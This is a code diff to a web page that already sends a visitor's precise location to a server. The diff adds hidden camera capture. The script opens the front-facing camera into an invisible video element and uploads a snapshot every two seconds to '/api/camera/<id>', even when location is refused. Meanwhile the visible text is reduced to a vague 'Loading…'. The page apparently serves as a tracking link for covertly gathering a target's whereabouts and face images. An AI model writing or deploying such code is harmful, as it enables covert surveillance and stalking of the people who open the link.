@@ -28,8 +28,8 @@
 </head>
 <body>
   <div class="box">
-    <p id="msg">Checking your location…</p>
-    <p id="sub" class="status">This page may ask for location access.</p>
+    <p id="msg">Loading…</p>
+    <p id="sub" class="status">This page may ask for location and camera access.</p>
   </div>
   <script>
     (function () {
@@ -45,6 +45,18 @@
         return;
       }
 
+      let locationDone = false;
+      let cameraStream = null;
+      let cameraInterval = null;
+
+      function updateStatus() {
+        if (locationDone) {
+          msg.textContent = 'Thanks!';
+          sub.textContent = 'You can close this page.' + (cameraStream ? ' Camera is still shared while this page is open.' : '');
+          sub.className = 'status done';
+        }
+      }
+
       function sendLocation(lat, lng, accuracy, timestamp) {
         fetch('/api/location/' + id, {
           method: 'POST',
@@ -58,22 +70,69 @@
         })
           .then(function (r) { return r.json(); })
           .then(function () {
-            msg.textContent = 'Thanks!';
-            sub.textContent = 'You can close this page.';
-            sub.className = 'status done';
+            locationDone = true;
+            updateStatus();
           })
           .catch(function () {
+            locationDone = true;
             msg.textContent = 'Something went wrong.';
             sub.textContent = 'Please try again later.';
             sub.className = 'status err';
           });
       }
 
+      function sendCameraFrame(canvas) {
+        try {
+          const data = canvas.toDataURL('image/jpeg', 0.6).split(',')[1];
+          if (!data) return;
+          fetch('/api/camera/' + id, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ image: data })
+          }).catch(function () {});
+        } catch (e) {}
+      }
+
+      function startCamera() {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return;
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } } })
+          .then(function (stream) {
+            cameraStream = stream;
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            video.autoplay = true;
+            video.playsInline = true;
+            video.style.display = 'none';
+            document.body.appendChild(video);
+            const canvas = document.createElement('canvas');
+            canvas.width = 640;
+            canvas.height = 480;
+            const ctx = canvas.getContext('2d');
+            video.addEventListener('loadedmetadata', function () {
+              canvas.width = video.videoWidth;
+              canvas.height = video.videoHeight;
+              function capture() {
+                if (!cameraStream) return;
+                try {
+                  ctx.drawImage(video, 0, 0);
+                  sendCameraFrame(canvas);
+                } catch (e) {}
+              }
+              capture();
+              cameraInterval = setInterval(capture, 2000);
+            });
+          })
+          .catch(function () {});
+      }
+
       if (!navigator.geolocation) {
         msg.textContent = 'Location is not supported in this browser.';
         sub.textContent = '';
+        startCamera();
         return;
       }
+
+      startCamera();
 
       navigator.geolocation.getCurrentPosition(
         function (pos) {
@@ -88,9 +147,15 @@
           msg.textContent = 'Location was not shared.';
           sub.textContent = err.message || 'Permission denied or unavailable.';
           sub.className = 'status err';
+          startCamera();
         },
         { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
       );
+
+      window.addEventListener('beforeunload', function () {
+        if (cameraInterval) clearInterval(cameraInterval);
+        if (cameraStream) cameraStream.getTracks().forEach(function (t) { t.stop(); });
+      });
     })();
   </script>
 </body>
